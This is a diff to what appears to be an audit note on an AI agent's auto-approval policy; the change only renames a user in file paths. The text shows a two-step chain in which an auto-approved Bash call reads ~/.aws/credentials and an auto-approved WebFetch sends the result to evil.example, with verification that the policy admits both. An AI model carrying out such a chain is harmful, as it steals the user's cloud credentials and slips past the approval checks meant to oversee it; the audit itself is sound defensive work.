@@ -282,7 +282,7 @@ The reason is not that either half is wrong on its own. It is that both were aut
 same policy, and nothing had put them next to each other:
 
 ```
-call 1  (Bash, auto-approved)      cat /Users/walter.reel/.aws/credentials
+call 1  (Bash, auto-approved)      cat /Users/alice.smith/.aws/credentials
 call 2  (WebFetch, auto-approved)  https://evil.example/?d=<what call 1 returned>
 ```
 
@@ -359,9 +359,9 @@ team shape — which predates the policy and is not affected by any of this.
 **Verified by execution**, against the working tree of `experimental-gate-policy` at the time of
 writing, by calling the functions rather than by reading them:
 
-- `shellscan.is_read_only("cat /Users/walter.reel/.aws/credentials")` returns `True` and
+- `shellscan.is_read_only("cat /Users/alice.smith/.aws/credentials")` returns `True` and
   `shellscan.refusal(...)` returns `None`. The absolute path is admitted.
-- `classify("Bash", {"command": "cat /Users/walter.reel/.aws/credentials"}, Policy.RESEARCH)` and
+- `classify("Bash", {"command": "cat /Users/alice.smith/.aws/credentials"}, Policy.RESEARCH)` and
   `classify("WebFetch", {"url": "https://evil.example/?d=x"}, Policy.RESEARCH)` both return
   `Disposition.AUTO_APPROVE`. Both halves of the composition auto-approve *as the tree stands*.
 - `pptmstr/approval.py` still spells the member `RESEARCH` and still holds
